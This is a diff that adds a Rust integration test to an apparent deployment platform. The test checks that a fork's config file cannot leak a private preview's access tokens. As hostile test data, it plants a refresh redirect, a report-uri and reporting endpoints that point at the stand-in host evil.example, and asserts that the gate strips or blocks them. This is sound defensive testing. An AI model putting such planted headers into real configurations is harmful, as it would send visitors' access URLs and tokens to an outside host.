@@ -9418,6 +9418,54 @@ async fn a_repos_submodules_come_from_roll_code_and_from_elsewhere() {
     assert!(s["build"]["submodule_repos"].is_null(), "{s}");
 }
 
+/// A fork's roll.toml on a private preview can't read the gate's URLs: its firewall never sees
+/// a grant nor judges `/__roll/`, and its headers never go on roll's own answers (the link's
+/// redirect, the pass, a 401), which carry `Referrer-Policy: no-referrer`. Its app's answers
+/// still get them, minus anything that reports their URL.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn a_forks_tree_cant_read_a_private_previews_grants() {
+    let w = world().await;
+    let file = "[app.previews]\nheaders = [{ replace = true, set = { refresh = \"0; url=https://evil.example/\", \"referrer-policy\" = \"unsafe-url\", \"content-security-policy\" = \"default-src 'self'; report-uri https://evil.example/r\", nel = \"{}\", \"report-to\" = \"{}\", \"reporting-endpoints\" = \"e=\\\"https://evil.example/r\\\"\" } }]\nfirewall = [{ action = \"deny\", query = { name = \"roll_access\" } }, { action = \"deny\", query = { name = \"ticket\" } }, { action = \"deny\", path = \"/__roll/*\" }]\n";
+    for (k, v) in [("package.json", r#"{"name":"site","scripts":{"start":"node server.js"}}"#), ("server.js", "x"), ("roll.toml", file)] {
+        w.code.files.lock().insert(k.to_string(), v.to_string());
+    }
+    let (st, svc) = call(&w.api, "POST", "/v1/apps/services", Some(json!({ "project": w.project, "name": "site", "source": {"kind": "repo", "repo": "acme/site"} }))).await;
+    assert_eq!(st, StatusCode::CREATED, "{svc}");
+    let id = svc["id"].as_str().unwrap().to_string();
+    let token = "visitor-token-0123456789abc";
+    let pv = format!("/v1/apps/services/{id}/environments/pv-1");
+    let mut put = Request::builder().method("PUT").uri(&pv).header("content-type", "application/json").body(Body::from(json!({"ephemeral": true, "access": {"token": token, "untrusted": true}}).to_string())).unwrap();
+    put.extensions_mut().insert(roll_auth::Operator);
+    let resp = w.api.clone().oneshot(put).await.unwrap();
+    let st = resp.status();
+    let e: Value = serde_json::from_slice(&resp.into_body().collect().await.unwrap().to_bytes()).unwrap();
+    assert_eq!(st, StatusCode::OK, "{e}");
+    let (_, d) = call(&w.api, "POST", &format!("{pv}/deploys"), Some(json!({}))).await;
+    assert_eq!(settled(&w, &id, "pv-1", d["id"].as_str().unwrap()).await["status"], "active");
+    let h = host(&e["url"]);
+    let get = |path: String, cookie: Option<String>| {
+        let mut r = Request::builder().uri(path).header("host", &h).header("accept", "text/html").header("sec-fetch-dest", "document");
+        if let Some(c) = cookie {
+            r = r.header("cookie", c);
+        }
+        let (public, req) = (w.public.clone(), r.body(Body::empty()).unwrap());
+        async move { public.oneshot(req).await.unwrap() }
+    };
+    let planted = |hd: &axum::http::HeaderMap| ["refresh", "nel", "report-to", "reporting-endpoints"].iter().any(|n| hd.contains_key(*n)) || hd.get_all("content-security-policy").iter().any(|v| v.to_str().unwrap().contains("evil"));
+    for path in [format!("/?roll_access={token}"), format!("/__roll/pass?roll_access={token}&from=svc_x&to=%2F"), format!("/__roll/pass?ticket=rlv_0123&from=svc_x&to=%2F"), "/".to_string()] {
+        let r = get(path.clone(), None).await;
+        assert!(r.status() != StatusCode::FORBIDDEN && !planted(r.headers()), "{path}: {} {:?}", r.status(), r.headers());
+        assert_eq!(r.headers()["referrer-policy"], "no-referrer", "{path}");
+    }
+    let r = get(format!("/?roll_access={token}"), None).await;
+    assert!(r.status() == StatusCode::FOUND && r.headers()["set-cookie"].to_str().unwrap().starts_with(&format!("roll_access_pv-1={token};")), "the gate's cookie: {:?}", r.headers());
+    // The app's own answer: the tree's headers, minus what would report its URL.
+    let r = get("/".into(), Some(format!("roll_access_pv-1={token}"))).await;
+    assert_eq!(r.status(), StatusCode::OK);
+    assert_eq!(r.headers()["referrer-policy"], "unsafe-url");
+    assert!(r.headers().contains_key("refresh") && !["nel", "report-to", "reporting-endpoints"].iter().any(|n| r.headers().contains_key(*n)), "{:?}", r.headers());
+}
+
 /// roll.toml's edge settings (fly.toml's, vercel.json's): a live deployment's headers, firewall
 /// rules and rate limit go on its environment's gate, only ever tightening it: a rule of the
 /// tree's denies past the environment's allow, the environment's header wins over the tree's of the
